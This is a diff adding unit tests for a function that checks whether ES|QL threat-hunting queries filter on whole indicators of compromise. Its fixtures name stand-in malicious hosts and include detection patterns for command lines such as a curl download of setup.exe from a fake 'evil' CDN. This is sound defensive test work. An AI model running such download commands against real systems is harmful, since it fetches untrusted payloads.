@@ -5,7 +5,12 @@
  * 2.0.
  */
 
-import { isEvidenceQuoteGrounded, assertEsqlGroundedInReport, clausesOf } from './report_grounding';
+import {
+  isEvidenceQuoteGrounded,
+  assertEsqlGroundedInReport,
+  clausesOf,
+  esqlHuntsExtractedIoc,
+} from './report_grounding';
 import { UNGROUNDED_QUERY_FIXTURES } from './ungrounded_query_fixtures';
 
 describe('isEvidenceQuoteGrounded', () => {
@@ -912,6 +917,65 @@ describe('assertEsqlGroundedInReport', () => {
     expect(
       assertEsqlGroundedInReport(query, { reportText: 'we searched logs-aws.*', iocValues: [] }).ok
     ).toBe(false);
+  });
+});
+
+describe('esqlHuntsExtractedIoc', () => {
+  const iocValues = [
+    'C:\\Users\\Public\\svchost.exe',
+    'https://cdn.evil-example.net/update/setup.exe',
+    'evil-example.org',
+    'admin@evil-corp.example',
+  ];
+
+  it.each([
+    'FROM logs-* | WHERE process.name LIKE "*svchost*"',
+    'FROM logs-* | WHERE process.command_line LIKE "*update*"',
+    'FROM logs-* | WHERE url.full LIKE "*https*"',
+    'FROM logs-* | WHERE url.full LIKE "*cdn.evil-example.net*"',
+    'FROM logs-* | WHERE process.name == "schtasks.exe" AND user.name LIKE "*admin*"',
+  ])('does not take a piece of an indicator for the indicator: %s', (query) => {
+    expect(esqlHuntsExtractedIoc(query, { iocValues })).toBe(false);
+  });
+
+  it.each([
+    'FROM logs-* | WHERE dns.question.name == "evil-example.org"',
+    'FROM logs-* | WHERE url.full LIKE "*evil-example.org*"',
+    'FROM logs-* | WHERE url.full == "https://cdn.evil-example.net/update/setup.exe"',
+    'FROM logs-* | WHERE process.name == "schtasks.exe" AND user.email == "admin@evil-corp.example"',
+  ])('accepts a filter on a whole indicator: %s', (query) => {
+    expect(esqlHuntsExtractedIoc(query, { iocValues })).toBe(true);
+  });
+
+  it.each([
+    'FROM logs-* | WHERE process.command_line LIKE "*curl https://cdn.evil-example.net/update/setup.exe*"',
+    'FROM logs-* | WHERE process.command_line LIKE "*nslookup evil-example.org*"',
+    'FROM logs-* | WHERE process.command_line == "ping -c 1 evil-example.org"',
+  ])('accepts a whole indicator with fixed text around it: %s', (query) => {
+    expect(esqlHuntsExtractedIoc(query, { iocValues })).toBe(true);
+  });
+
+  it.each([
+    'FROM logs-* | WHERE dns.question.name == "notevil-example.org"',
+    'FROM logs-* | WHERE dns.question.name LIKE "*evil-example.organic*"',
+  ])('does not find an indicator inside a longer word: %s', (query) => {
+    expect(esqlHuntsExtractedIoc(query, { iocValues })).toBe(false);
+  });
+
+  it.each([
+    'FROM logs-* | WHERE MATCH_PHRASE(process.command_line, "curl https://cdn.evil-example.net/update/setup.exe")',
+    'FROM logs-* | WHERE MATCH_PHRASE(process.command_line, "nslookup evil-example.org")',
+    'FROM logs-* | WHERE MATCH_PHRASE(dns.question.name, "evil-example.org")',
+  ])('accepts a phrase that carries a whole indicator: %s', (query) => {
+    expect(esqlHuntsExtractedIoc(query, { iocValues })).toBe(true);
+  });
+
+  it.each([
+    'FROM logs-* | WHERE MATCH_PHRASE(process.command_line, "curl update")',
+    'FROM logs-* | WHERE MATCH_PHRASE(process.command_line, "curl cdn.evil-example.net")',
+    'FROM logs-* | WHERE MATCH(process.command_line, "curl evil-example.org")',
+  ])('does not accept a phrase or an any-word match without a whole indicator: %s', (query) => {
+    expect(esqlHuntsExtractedIoc(query, { iocValues })).toBe(false);
   });
 });
 
